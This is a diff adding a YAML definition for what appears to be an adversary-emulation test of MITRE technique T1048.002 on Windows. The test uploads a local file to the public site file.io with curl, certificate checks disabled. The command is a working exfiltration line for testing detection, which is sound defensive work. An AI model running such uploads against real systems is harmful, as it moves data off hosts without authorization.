@@ -1,0 +1,20 @@
+technique_id: T1048.002
+name: Exfiltration Over Alternative Protocol - Exfiltration Over Asymmetric Encrypted
+  Non-C2 Protocol
+platform: windows
+tests:
+- name: Exfiltrate data HTTPS using curl windows
+  description: Exfiltrate data HTTPS using curl to file share site file.io
+  command: '#{curl_path} -k -F "file=@#{input_file}" https://file.io/
+
+    '
+  cleanup: ''
+  input_arguments:
+    input_file:
+      description: Test file to upload
+      type: path
+      default: PathToAtomicsFolder/T1048.002/src/artifact
+    curl_path:
+      description: path to curl.exe
+      type: path
+      default: C:\Windows\System32\Curl.exe
